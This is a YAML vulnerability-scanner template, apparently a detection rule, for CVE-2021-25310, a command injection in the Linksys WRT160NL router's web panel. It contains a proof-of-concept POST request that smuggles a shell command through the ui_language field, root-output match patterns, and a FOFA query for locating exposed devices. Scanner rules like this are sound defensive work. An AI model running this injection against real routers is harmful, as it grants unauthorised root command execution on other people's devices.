@@ -1,0 +1,132 @@
+Id:
+VulnIde: 'vuln-Tss-5087'
+Name: 'Linksys-WRT160NL-身份验证命令注入（CVE-2021-25310）'
+CVEId: 'CVE-2021-25310'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/apply.cgi;session_?id=8e780f3bcc71e19a37cc3e60a5576241'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:79.0) Gecko/20100101 Firefox/79.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,/;q=0.8
+      Content-Type: application/x-www-form-urlencoded
+      Referer: http://192.168.1.150/index.asp;session_id=8e780f3bcc71e19a37cc3e60a5576241
+    PostData: |-
+      pptp_dhcp=0&(...)&ui_language=es||ls>/tmp/b||&(...)
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Linksys-WRT160NL-身份验证命令注入（CVE-2021-25310）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ELinksys-WRT160NL-身份验证命令注入（CVE-2021-25310）%3C/h1%3E
+  %3Ch1%3ELinksys WRT160NL 身份验证命令注入（CVE-2021-25310）%3C/h1%3E
+  %3Cp%3EFOFA:%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eapp="LINKSYS-WRT160NL"
+  %3C/pre%3E
+  %3Cp%3E成功利用此漏洞可能导致在受影响的设备上远程执行代码。%3C/p%3E
+  %3Cp%3E管理Web面板允许用户更改UI语言，以将POST请求发送到apply.cgi。该参数在内部作为系统命令中文件系统路径的一部分。缺少输出编码和输入验证，使经过身份验证的攻击者能够注入将以root特权执行系统命令。%3C/p%3E
+  %3Cp%3EPoC：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /apply.cgi;session_id=8e780f3bcc71e19a37cc3e60a5576241 HTTP/1.1
+  Host: 192.168.1.150
+  User-Agent: Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:79.0) Gecko/20100101 Firefox/79.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,/;q=0.8
+  Accept-Language: es-ES,es;q=0.8,en-US;q=0.5,en;q=0.3
+  Accept-Encoding: gzip, deflate
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 854
+  Origin: http://192.168.1.150
+  Connection: close
+  Referer: http://192.168.1.150/index.asp;session_id=8e780f3bcc71e19a37cc3e60a5576241
+  Upgrade-Insecure-Requests: 1
+  pptp_dhcp=0&(...)&ui_language=es||ls>/tmp/b||&(...)
+  %3C/pre%3E
+  %3Cp%3Eref：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E%3Ca href="https://research.nccgroup.com/2021/01/28/technical-advisory-linksys-wrt160nl-a
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-6910）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106910
+  https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2021-25310
+  https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2021-25310%3C/a%3E%3C/li%3E
+  https://www.yuque.com/lemonlove7/wiki/vubwae
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Linksys-WRT160NL-身份验证命令注入（CVE-2021-25310）
+    Description: |
+      【语料描述】Linksys-WRT160NL-身份验证命令注入（CVE-2021-25310）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ELinksys-WRT160NL-身份验证命令注入（CVE-2021-25310）%3C/h1%3E
+      %3Ch1%3ELinksys WRT160NL 身份验证命令注入（CVE-2021-25310）%3C/h1%3E
+      %3Cp%3EFOFA:%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eapp="LINKSYS-WRT160NL"
+      %3C/pre%3E
+      %3Cp%3E成功利用此漏洞可能导致在受影响的设备上远程执行代码。%3C/p%3E
+      %3Cp%3E管理Web面板允许用户更改UI语言，以将POST请求发送到apply.cgi。该参数在内部作为系统命令中文件系统路径的一部分。缺少输出编码和输入验证，使经过身份验证的攻击者能够注入将以root特权执行系统命令。%3C/p%3E
+      %3Cp%3EPoC：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /apply.cgi;session_id=8e780f3bcc71e19a37cc3e60a5576241 HTTP/1.1
+      Host: 192.168.1.150
+      User-Agent: Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:79.0) Gecko/20100101 Firefox/79.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,/;q=0.8
+      Accept-Language: es-ES,es;q=0.8,en-US;q=0.5,en;q=0.3
+      Accept-Encoding: gzip, deflate
+      Content-Type: application/x-www-form-urlencoded
+      Content-Length: 854
+      Origin: http://192.168.1.150
+      Connection: close
+      Referer: http://192.168.1.150/index.asp;session_id=8e780f3bcc71e19a37cc3e60a5576241
+      Upgrade-Insecure-Requests: 1
+      pptp_dhcp=0&(...)&ui_language=es||ls>/tmp/b||&(...)
+      %3C/pre%3E
+      %3Cp%3Eref：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E%3Ca href="https://research.nccgroup.com/2021/01/28/technical-advisory-linksys-wrt160nl-a
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-6910）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-6910)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-6910). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
